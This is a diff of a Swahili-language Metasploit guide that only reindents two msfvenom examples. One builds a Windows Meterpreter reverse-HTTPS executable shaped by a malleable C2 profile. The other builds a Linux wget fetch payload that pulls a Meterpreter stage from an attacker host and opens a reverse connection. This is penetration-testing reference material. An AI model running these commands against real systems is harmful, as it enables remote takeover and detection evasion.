@@ -32,8 +32,8 @@ Alama zinazoonyeshwa hapa huchagua vibambo visivyofaa, umbizo la matokeo, encode
 Metasploit 6.5 iliongeza chaguo la `MALLEABLEC2` kwenye payloads za staged na stageless reverse HTTP(S) Meterpreter. Wasifu unaweza kubadilisha URIs, user agents, vichwa vya request/response, uwekaji wa connection-ID na encodings/wrappers za body zinazotumika. Payload iliyozalishwa na handler yake lazima zipakie **wasifu uleule wa ndani**. Request ya awali ya payload ya staged ya kuomba Meterpreter stage haifanyiwi shaping, hivyo pendelea payload ya stageless kama `windows/x64/meterpreter_reverse_https` wakati request ya kwanza lazima pia ilingane na wasifu.<sup>[[3]](#references)</sup>
 ```bash
 msfvenom -p windows/x64/meterpreter_reverse_https \
-LHOST=10.10.10.10 LPORT=443 MALLEABLEC2=/opt/profiles/web.profile \
--f exe -o reverse_https.exe
+  LHOST=10.10.10.10 LPORT=443 MALLEABLEC2=/opt/profiles/web.profile \
+  -f exe -o reverse_https.exe
 ```
 Sanidi matching handler kwa payload na profile zinazofanana:<sup>[[3]](#references)</sup>
 ```text
@@ -157,8 +157,8 @@ Fetch payloads hutengeneza command inayofanya utility inayopatikana kwenye targe
 Kwa mfano, tengeneza command ya Linux `wget` inayopata payload ya x64 Meterpreter kutoka port 8080 na kuunganisha tena kwenye port 4444:<sup>[[2]](#references)</sup>
 ```bash
 msfvenom -p cmd/linux/http/x64/meterpreter/reverse_tcp \
-FETCH_COMMAND=WGET FETCH_SRVHOST=10.10.10.10 FETCH_SRVPORT=8080 \
-LHOST=10.10.10.10 LPORT=4444 -f raw
+  FETCH_COMMAND=WGET FETCH_SRVHOST=10.10.10.10 FETCH_SRVPORT=8080 \
+  LHOST=10.10.10.10 LPORT=4444 -f raw
 ```
 Anzisha **fetch handler** kwa mipangilio ileile; ina-host ELF iliyotengenezwa na pia inaanzisha handler kwa payload ya Meterpreter inayotolewa:<sup>[[2]](#references)</sup>
 ```text
